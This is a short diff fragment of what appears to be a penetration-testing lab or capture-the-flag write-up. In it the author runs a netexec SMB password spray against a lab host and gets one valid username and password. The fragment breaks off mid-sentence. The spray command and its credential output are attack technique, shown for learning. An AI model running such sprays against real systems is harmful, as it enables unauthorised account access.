@@ -170,6 +170,10 @@ Spring2026
 Ill grab some of the weak passwords, according to the PDF there is no account lockout, so i dont need to worry about the amount of attempts
 
 ```python
+❯❯❯ nxc smb sideload.hsm -u users.txt -p passwords.txt --continue-on-success
 
+SMB         10.0.26.97      445    EC2AMAZ-KQH42LS  [+] EC2AMAZ-KQH42LS\jade.moreno:Winter2026 
 ```
+
+I have compromis
 
